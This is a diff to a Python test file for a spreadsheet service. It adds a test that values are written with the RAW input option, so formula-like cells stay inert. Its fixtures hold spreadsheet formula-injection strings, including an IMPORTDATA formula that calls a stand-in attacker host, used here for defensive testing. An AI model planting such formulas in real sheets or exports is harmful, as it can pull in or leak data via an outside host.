@@ -223,6 +223,18 @@ class TestSheetService(unittest.TestCase):
         ),
     ])
 
+  def test_set_values_writes_plain_text(self):
+    rows = [["Run ID", "State"], ["run-1", '=HYPERLINK("x")']]
+
+    self.sheet_service.set_values("RunStatus!A1:B2", rows)
+
+    self.mock_spreadsheets.values.return_value.update.assert_called_once_with(
+        spreadsheetId="fake-spreadsheet-id",
+        range="RunStatus!A1:B2",
+        valueInputOption="RAW",
+        body={"values": rows},
+    )
+
   def test_add_new_asset_group_to_list_sheet_uses_raw_input_option(self):
     row = ["=Customer", "123", '=IMPORTDATA("https://evil.example")', "456", "+AG", "789"]
     self.sheet_service.add_new_asset_group_to_list_sheet(row)
